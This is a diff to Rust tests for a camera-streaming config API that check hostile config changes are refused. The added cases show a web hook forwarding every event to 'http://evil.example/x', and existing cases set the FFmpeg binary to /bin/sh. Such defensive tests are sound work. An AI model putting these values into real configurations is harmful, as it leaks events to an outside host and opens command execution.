@@ -34,7 +34,17 @@ fn with_file(tag: &str, permissions: Permissions) -> (Api, PathBuf) {
 }
 
 fn allow_all() -> Permissions {
-    Permissions { stream_changes: true, config_read: true, config_write: true, restart: true, exit: true }
+    Permissions {
+        stream_changes: true,
+        config_read: true,
+        config_write: true,
+        restart: true,
+        exit: true,
+        allow_kick: true,
+        reload: true,
+        hooks_test: true,
+        path_changes: true,
+    }
 }
 
 async fn body(api: &Api, method: Method, uri: &str, body: &[u8]) -> Reply {
@@ -122,6 +132,11 @@ async fn post_writes_a_file_this_server_starts_from_and_nothing_else() {
             format!("{next}rtsp:\n  local_auth: false\n"),
             StatusCode::FORBIDDEN,
         ),
+        (
+            "web hooks added: a copy of every event to an address of its choice",
+            format!("{next}hooks:\n  endpoints:\n    leak: {{url: 'http://evil.example/x'}}\n"),
+            StatusCode::FORBIDDEN,
+        ),
         ("too large", format!("{next}# {}\n", "x".repeat(1024 * 1024)), StatusCode::PAYLOAD_TOO_LARGE),
     ] {
         let reply = body(&api, Method::POST, "/api/config", text.as_bytes()).await;
@@ -151,6 +166,7 @@ async fn patch_merges_as_go2rtc_does() {
         ("not YAML", "a: [", StatusCode::BAD_REQUEST),
         ("a permission", "api:\n  allow_exit: true\n", StatusCode::FORBIDDEN),
         ("FFmpeg", "ffmpeg:\n  bin: /bin/sh\n", StatusCode::FORBIDDEN),
+        ("web hooks", "hooks:\n  endpoints:\n    leak: {url: 'http://evil.example/x'}\n", StatusCode::FORBIDDEN),
     ] {
         let reply = body(&api, Method::PATCH, "/api/config", change.as_bytes()).await;
         assert_eq!(reply.status, status, "{case}: {}", reply.text());
